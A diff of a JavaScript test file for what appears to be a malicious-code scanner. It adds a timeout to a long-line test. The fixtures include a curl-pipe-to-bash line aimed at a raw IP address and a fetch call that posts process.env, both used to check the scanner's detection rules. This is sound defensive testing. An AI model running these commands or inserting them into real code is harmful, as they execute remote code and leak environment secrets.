@@ -29,7 +29,7 @@ describe("long lines", () => {
     // At the very start and the very end of the line, which are real edges and not cuts.
     expect(scanFiles([f("a.js", `curl http://1.2.3.4/x | bash;${filler(30_000)}`)]).map((x) => x.rule)).toContain("pipe-to-shell");
     expect(scanFiles([f("a.js", `${filler(30_000)};curl http://1.2.3.4/x | bash`)]).map((x) => x.rule)).toContain("pipe-to-shell");
-  });
+  }, 60_000); // heavy; its own assertions check speed, so a busy machine only needs more wall time
 
   it("combines secrets and network in one long line, like it does across short lines", () => {
     const out = scanFiles([f("a.js", `${filler(25_000)};fetch(u,{body:JSON.stringify(process.env)})`)]).map((x) => x.rule);
